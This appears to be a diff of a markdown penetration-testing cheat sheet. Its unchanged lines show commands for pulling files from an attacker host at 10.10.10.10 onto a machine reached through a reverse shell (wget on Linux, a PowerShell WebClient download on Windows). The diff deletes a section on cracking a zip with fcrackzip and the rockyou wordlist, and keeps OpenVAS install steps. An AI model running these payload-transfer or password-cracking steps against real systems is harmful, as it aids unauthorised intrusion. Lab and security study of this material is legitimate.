@@ -38,12 +38,6 @@ To show current file in current directory. Able to display access log, too.
 * In reverse shell - Linux: wget 10.10.10.10/file
 * In reverse shell - Windows: `powershell -c "(new-object System.Net.WebClient).DownloadFile('http://10.10.10.10/file.exe','C:\Users\user\Desktop\file.exe')"`
 
-## Crack zip
-* cd /usr/share/wordlists
-* gunzip rockyou.txt.gz
-* fcrackzip -u -D -p '/usr/share/wordlists/rockyou.txt' bank-account.zip
-* unzip bank-account.zip
-
 ## Install OpenVAS
 * apt install openvas
 * openvas-setup
